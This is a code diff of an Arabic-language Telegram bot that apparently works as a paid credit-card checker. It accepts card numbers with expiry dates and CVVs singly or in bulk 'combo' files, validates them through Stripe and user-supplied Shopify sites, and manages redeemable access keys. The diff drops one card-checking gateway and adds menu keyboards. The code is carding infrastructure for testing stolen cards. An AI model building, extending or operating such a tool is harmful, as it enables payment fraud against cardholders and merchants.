         STATE.pop(tg, None)
         _, msg = DB.redeem(tg, t)
-        return await update.message.reply_text(msg, parse_mode=ParseMode.HTML)
+        return await update.message.reply_text(msg, parse_mode=ParseMode.HTML,
+                                               reply_markup=kb_main(tg))
     if step == "shopify_site":
         if " " in t or "." not in t:
             return await update.message.reply_text("رابط غير صحيح.")
         st["site"] = t
         st["step"] = "shopify_file"
         return await update.message.reply_text("📄 أرسل ملف .txt", reply_markup=kb_cancel())
+    # ═══ Stripe card ═══
     if step == "stripe_card":
         STATE.pop(tg, None)
         if not parse_card(normalize_card(t)):
@@ -1252,13 +1011,6 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
                 "❌ صيغة البطاقة غير صالحة.\nمثال: <code>4242424242424242|12|28|123</code>",
                 parse_mode=ParseMode.HTML)
         return await stripe_run_single(update, u, normalize_card(t))
-    if step == "bkee_card":
-        STATE.pop(tg, None)
-        if not parse_card(normalize_card(t)):
-            return await update.message.reply_text(
-                "❌ صيغة البطاقة غير صالحة.\nمثال: <code>4242424242424242|12|28|123</code>",
-                parse_mode=ParseMode.HTML)
-        return await bkee_run_single(update, u, normalize_card(t))
 
 
 async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -1283,6 +1035,7 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not st:
         return
 
+    # ═══ Stripe Combo ═══
     if st["step"] == "stripe_bulk":
         STATE.pop(tg, None)
         lines = [l.strip() for l in raw.replace("\r", "").splitlines() if l.strip()]
@@ -1300,23 +1053,7 @@ async def on_doc(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             return await update.message.reply_text("❌ لا بطاقات صالحة في الملف.")
         return await stripe_run_bulk(update, u, cards)
 
-    if st["step"] == "bkee_bulk":
-        STATE.pop(tg, None)
-        lines = [l.strip() for l in raw.replace("\r", "").splitlines() if l.strip()]
-        cards, seen = [], set()
-        for l in lines:
-            p = parse_card(normalize_card(l))
-            if not p:
-                continue
-            card = "|".join(p)
-            if card in seen:
-                continue
-            seen.add(card)
-            cards.append(card)
-        if not cards:
-            return await update.message.reply_text("❌ لا بطاقات صالحة في الملف.")
-        return await bkee_run_bulk(update, u, cards)
-
+    # ═══ Shopify bulk ═══
     if st["step"] != "shopify_file":
         return
     site = st.get("site")
@@ -1346,7 +1083,6 @@ def main():
     for name, fn in [
         ("start", start), ("sh", sh_cmd), ("msh", msh_cmd),
         ("st", st_cmd), ("stm", stm_cmd),
-        ("bk", bk_cmd), ("bkm", bkm_cmd),
         ("redeem", redeem_cmd), ("me", me_cmd), ("ping", ping), ("cancel", cancel),
         ("admin", admin), ("panel", admin), ("stats", stats_cmd), ("addshop", addshop),
         ("genkey", genkey), ("keys", keys_cmd), ("revoke", revoke),
